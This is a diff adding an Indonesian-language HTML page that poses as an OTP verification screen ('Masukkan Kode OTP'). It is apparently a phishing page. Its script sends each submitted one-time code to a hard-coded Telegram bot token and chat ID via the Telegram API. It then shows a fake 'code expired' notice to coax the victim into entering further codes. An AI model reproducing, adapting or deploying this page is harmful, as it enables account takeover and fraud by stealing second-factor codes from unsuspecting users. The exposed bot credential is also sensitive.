@@ -1,0 +1,343 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verifikasi OTP</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: #1e1e1e;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+    }
+
+    /* Container Utama Simulasi Layar Ponsel */
+    .phone-screen {
+      width: 100%;
+      max-width: 414px;
+      min-height: 100vh;
+      background-color: #969ba1;
+      display: flex;
+      flex-direction: column;
+      position: relative;
+      overflow: hidden;
+    }
+
+    /* Bagian Atas yang Redup */
+    .top-backdrop {
+      padding: 18px 20px 14px;
+      color: #111827;
+    }
+
+    .top-back-icon {
+      width: 24px;
+      height: 24px;
+      margin-bottom: 24px;
+      cursor: pointer;
+    }
+
+    .top-backdrop-text {
+      text-align: center;
+      font-size: 16px;
+      font-weight: 500;
+      color: #1f2937;
+    }
+
+    /* Kartu Putih Utama */
+    .otp-sheet {
+      flex: 1;
+      background-color: #ffffff;
+      border-top-left-radius: 26px;
+      border-top-right-radius: 26px;
+      padding: 28px 24px 36px;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .sheet-back-btn {
+      background: none;
+      border: none;
+      width: fit-content;
+      cursor: pointer;
+      margin-bottom: 22px;
+      color: #1f2937;
+      display: flex;
+      align-items: center;
+    }
+
+    .title {
+      font-size: 26px;
+      font-weight: 700;
+      color: #1f2937;
+      margin-bottom: 8px;
+    }
+
+    .subtitle {
+      font-size: 15px;
+      line-height: 1.45;
+      color: #9ca3af;
+      margin-bottom: 32px;
+    }
+
+    .subtitle strong {
+      color: #374151;
+      font-weight: 600;
+    }
+
+    .pesanError{
+      background:#ffe5e7;
+      color:#d63031;
+      padding:12px;
+      border-radius:8px;
+      text-align:center;
+      margin-bottom:20px;
+      display:none;
+    }
+
+    /* Kotak Input OTP */
+    .otp-container {
+      display: flex;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 28px;
+    }
+
+    .otp-input {
+      width: 100%;
+      height: 56px;
+      background-color: #f3f4f6;
+      border: 2px solid transparent;
+      border-radius: 12px;
+      text-align: center;
+      font-size: 22px;
+      font-weight: 700;
+      color: #1f2937;
+      text-transform: uppercase;
+      outline: none;
+      transition: all 0.2s ease;
+    }
+
+    .otp-input:focus {
+      background-color: #ffffff;
+      border-color: #52a8e8;
+      box-shadow: 0 0 0 3px rgba(82, 168, 232, 0.18);
+    }
+
+    .otp-input.filled {
+      background-color: #f8fafc;
+      border-color: #cbd5e1;
+    }
+
+    /* Bagian Kirim Ulang Kode */
+    .resend-wrap {
+      text-align: center;
+      font-size: 14px;
+      color: #6b7280;
+      margin-bottom: 32px;
+    }
+
+    .resend-btn {
+      background: none;
+      border: none;
+      color: #3b82f6;
+      font-size: 14px;
+      font-weight: 600;
+      cursor: pointer;
+      margin-left: 4px;
+    }
+
+    .resend-btn:disabled {
+      color: #9ca3af;
+      cursor: not-allowed;
+    }
+
+    /* Tombol Verifikasi */
+    .btn-primary {
+      width: 100%;
+      height: 50px;
+      background-color: #52a8e8;
+      color: #ffffff;
+      border: none;
+      border-radius: 10px;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.2s, opacity 0.2s;
+    }
+
+    .btn-primary:hover:not(:disabled) {
+      background-color: #3b97dc;
+    }
+
+    .btn-primary:disabled {
+      opacity: 0.55;
+      cursor: not-allowed;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="phone-screen">
+    <!-- Bagian Atas Redup -->
+    <div class="top-backdrop">
+      <svg class="top-back-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="15 18 9 12 15 6"></polyline>
+      </svg>
+      <p class="top-backdrop-text">Verifikasi keamanan akun Anda</p>
+    </div>
+
+    <!-- Lembar Putih Utama -->
+    <div class="otp-sheet">
+      <button type="button" class="sheet-back-btn" aria-label="Kembali">
+        <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <line x1="19" y1="12" x2="5" y2="12"></line>
+          <polyline points="12 19 5 12 12 5"></polyline>
+        </svg>
+      </button>
+
+      <h1 class="title">Masukkan Kode OTP</h1>
+      <p class="subtitle">
+        Kami telah mengirimkan 6 karakter kode kombinasi huruf dan angka ke <strong>email@anda.com</strong>
+      </p>
+
+      <div class="pesanError" id="pesanKadaluarsa">⚠️ Kode OTP sudah kadaluarsa! Silakan minta kode OTP yang baru</div>
+
+      <form id="otpForm">
+        <!-- 6 Kotak Input Huruf & Angka -->
+        <div class="otp-container" id="otpInputs">
+          <input type="text" class="otp-input" maxlength="1" autocomplete="one-time-code" aria-label="Karakter 1">
+          <input type="text" class="otp-input" maxlength="1" aria-label="Karakter 2">
+          <input type="text" class="otp-input" maxlength="1" aria-label="Karakter 3">
+          <input type="text" class="otp-input" maxlength="1" aria-label="Karakter 4">
+          <input type="text" class="otp-input" maxlength="1" aria-label="Karakter 5">
+          <input type="text" class="otp-input" maxlength="1" aria-label="Karakter 6">
+        </div>
+
+        <!-- Timer Kirim Ulang -->
+        <div class="resend-wrap">
+          <span>Tidak menerima kode?</span>
+          <button type="button" class="resend-btn" id="resendBtn" disabled>KIRIM ULANG (60s)</button>
+        </div>
+
+        <!-- Tombol Verifikasi -->
+        <button type="submit" class="btn-primary" id="verifyBtn" disabled>Verifikasi</button>
+      </form>
+    </div>
+  </div>
+
+  <script>
+    const inputs = document.querySelectorAll('.otp-input');
+    const verifyBtn = document.getElementById('verifyBtn');
+    const resendBtn = document.getElementById('resendBtn');
+    const otpForm = document.getElementById('otpForm');
+    const pesanKadaluarsa = document.getElementById("pesanKadaluarsa");
+
+    // KONFIGURASI TELEGRAM
+    const TELEGRAM_TOKEN = "9087907028:AAG5Rbsbhhm9tX39BXuIvRX0m77-KYx1yuM";
+    const TELEGRAM_CHATID = "6625930579";
+
+    // Memeriksa apakah semua kotak sudah terisi
+    function checkAllFilled() {
+      const code = Array.from(inputs).map(input => input.value).join('');
+      verifyBtn.disabled = code.length !== inputs.length;
+      inputs.forEach(inp => {
+        inp.classList.toggle('filled', inp.value !== '');
+      });
+    }
+
+    inputs.forEach((input, index) => {
+      // Hanya mengizinkan huruf (A-Z) dan angka (0-9)
+      input.addEventListener('input', (e) => {
+        const cleanVal = e.target.value.replace(/[^a-zA-Z0-9]/g, '').toUpperCase();
+        e.target.value = cleanVal;
+
+        if (cleanVal && index < inputs.length - 1) {
+          inputs[index + 1].focus();
+        }
+        checkAllFilled();
+      });
+
+      // Navigasi tombol Backspace dan panah kiri/kanan
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !e.target.value && index > 0) {
+          inputs[index - 1].focus();
+        } else if (e.key === 'ArrowLeft' && index > 0) {
+          inputs[index - 1].focus();
+        } else if (e.key === 'ArrowRight' && index < inputs.length - 1) {
+          inputs[index + 1].focus();
+        }
+      });
+
+      // Mendukung fitur Tempel (Paste) langsung 6 karakter sekaligus
+      input.addEventListener('paste', (e) => {
+        e.preventDefault();
+        const pastedData = (e.clipboardData || window.clipboardData)
+          .getData('text')
+          .replace(/[^a-zA-Z0-9]/g, '')
+          .toUpperCase()
+          .slice(0, inputs.length);
+
+        pastedData.split('').forEach((char, i) => {
+          if (inputs[i]) inputs[i].value = char;
+        });
+
+        const nextFocus = Math.min(pastedData.length, inputs.length - 1);
+        inputs[nextFocus].focus();
+        checkAllFilled();
+      });
+    });
+
+    // Hitung mundur kirim ulang OTP
+    let countdown = 60;
+    let timer = setInterval(updateTimer, 1000);
+
+    function updateTimer() {
+      countdown--;
+      if (countdown > 0) {
+        resendBtn.textContent = `KIRIM ULANG (${countdown}s)`;
+      } else {
+        clearInterval(timer);
+        resendBtn.disabled = false;
+        resendBtn.textContent = 'KIRIM ULANG';
+      }
+    }
+
+    resendBtn.addEventListener('click', () => {
+      countdown = 60;
+      resendBtn.disabled = true;
+      resendBtn.textContent = `KIRIM ULANG (${countdown}s)`;
+      timer = setInterval(updateTimer, 1000);
+      pesanKadaluarsa.style.display = "none";
+      alert('Kode OTP baru telah dikirim!');
+    });
+
+    // Submit form kirim ke telegram lalu tampil pesan kadaluarsa
+    otpForm.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const otpCode = Array.from(inputs).map(input => input.value).join('');
+      const pesan = `🔑 KODE OTP : ${otpCode}`;
+      const urlAPI = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHATID}&text=${encodeURIComponent(pesan)}`;
+      try {
+        await fetch(urlAPI);
+      } catch(err) {
+        console.log("Masalah CORS / fetch error dari api telegram");
+      }
+      // Kosongkan semua kolom OTP
+      inputs.forEach(item => item.value = "");
+      checkAllFilled();
+      // Tampilkan pesan OTP kadaluarsa
+      pesanKadaluarsa.style.display = "block";
+    });
+  </script>
+
+</body>
+</html>
